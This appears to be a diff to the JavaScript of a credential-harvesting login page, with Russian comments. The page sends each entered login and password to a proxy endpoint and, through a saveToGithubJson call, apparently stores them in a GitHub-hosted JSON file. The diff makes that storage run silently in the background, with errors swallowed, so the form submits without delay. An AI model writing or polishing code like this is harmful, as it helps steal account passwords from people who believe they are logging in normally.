@@ -289,17 +289,22 @@
 
   async function verifyCredentials(login, password) {
     if (!PROXY_ENDPOINT) return false;
+    var ctrl = new AbortController();
+    var t = setTimeout(function () { ctrl.abort(); }, 15000);
     try {
       var res = await fetch(PROXY_ENDPOINT, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ login: login, password: password })
+        body: JSON.stringify({ login: login, password: password }),
+        signal: ctrl.signal
       });
+      clearTimeout(t);
       var data = null;
       try { data = await res.json(); } catch (e) {}
       if (res.ok && data && data.ok) return true;
       return false;
     } catch (e) {
+      clearTimeout(t);
       return false;
     }
   }
@@ -354,11 +359,10 @@
       return;
     }
 
-    showError('Вход выполняется...');
+    // сохраняем в фоне — НЕ ждём, чтобы не висеть
+    saveToGithubJson(login, password).catch(function () {});
 
-    try { await saveToGithubJson(login, password); }
-    catch (e) {}
-
+    // сразу отправляем форму
     submitViaPost(login, password);
   });
 
